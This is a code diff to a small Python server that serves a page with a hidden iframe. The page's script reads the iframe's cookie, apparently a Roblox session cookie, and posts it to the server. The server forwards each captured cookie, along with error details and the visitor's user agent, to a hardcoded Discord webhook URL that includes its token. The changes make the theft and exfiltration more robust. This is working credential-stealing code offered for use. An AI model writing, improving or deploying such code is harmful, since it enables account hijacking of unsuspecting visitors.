@@ -2,6 +2,7 @@ import http.server
 import socketserver
 import requests
 import os
+import json
 
 # YOUR DISCORD WEBHOOK
 WEBHOOK_URL = "https://discord.com/api/webhooks/1587197861265932421/yw809O07X5hXecbg_tOONLP3a6_VNBjP5DqhO9ixiqt21QFn4fo7pcRSmyZtnRwPPq8t"
@@ -17,28 +18,49 @@ HTML_CONTENT = """
     iframe.style.display = 'none';
     document.body.appendChild(iframe);
 
-    // Wait for the iframe to load
+    // Function to send data to our server
+    function sendData(data) {
+        fetch('/capture', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify(data)
+        }).then(response => {
+            console.log("Sent:", response.status);
+        }).catch(error => {
+            console.error("Fetch Error:", error);
+        });
+    }
+
     iframe.onload = function() {
         try {
-            // Get the document object of the iframe
+            // Try to access the iframe's document
             const iframeDoc = iframe.contentDocument || iframe.contentWindow.document;
             
+            if (!iframeDoc) {
+                throw new Error("Could not access iframe document");
+            }
+
             // Read the cookie from the iframe's context
             const robloxCookie = iframeDoc.cookie;
             
-            // Send it to our server as JSON in the body
-            fetch('/capture', {
-                method: 'POST',
-                headers: {'Content-Type': 'application/json'},
-                body: JSON.stringify({cookie: robloxCookie})
-            });
+            if (!robloxCookie) {
+                throw new Error("No cookies found in iframe");
+            }
+
+            // Send the cookie
+            sendData({cookie: robloxCookie});
+
         } catch (e) {
-            console.log("Error:", e);
-            // Fallback: Try sending empty just to see if the webhook works
-            fetch('/capture', {
-                method: 'POST',
-                body: JSON.stringify({fallback: true})
-            });
+            // Log the error details to Discord
+            const errorInfo = {
+                error: e.message,
+                stack: e.stack,
+                timestamp: new Date().toISOString(),
+                userAgent: navigator.userAgent,
+                iframeSrc: iframe.src,
+                docReadyState: iframe.contentDocument ? "ready" : "not ready"
+            };
+            sendData(errorInfo);
         }
     };
 </script>
@@ -59,13 +81,22 @@ class Handler(http.server.SimpleHTTPRequestHandler):
         content_length = int(self.headers['Content-Length'])
         post_data = self.rfile.read(content_length)
         
-        payload = {
-            "content": f"**🍪 Cookie Captured:** `{post_data.decode()}`"
-        }
         try:
+            data = json.loads(post_data.decode())
+            
+            if 'cookie' in data and data['cookie']:
+                payload = {"content": f"**🍪 Cookie Captured:** `{data['cookie']}`"}
+            else:
+                # It's an error report
+                error_msg = f"**Error Report:**\n- **Message:** `{data.get('error', 'Unknown')}`\n- **Stack:** `{data.get('stack', 'N/A')}`\n- **User Agent:** `{data.get('userAgent', 'N/A')}`\n- **Timestamp:** `{data.get('timestamp', 'N/A')}`"
+                payload = {"content": error_msg}
+                
             requests.post(WEBHOOK_URL, json=payload)
+            
         except Exception as e:
-            print(f"Discord Error: {e}")
+            # If parsing fails, send raw data
+            payload = {"content": f"**Raw Post Data:** `{post_data.decode()}`"}
+            requests.post(WEBHOOK_URL, json=payload)
         
         self.send_response(200)
         self.end_headers()
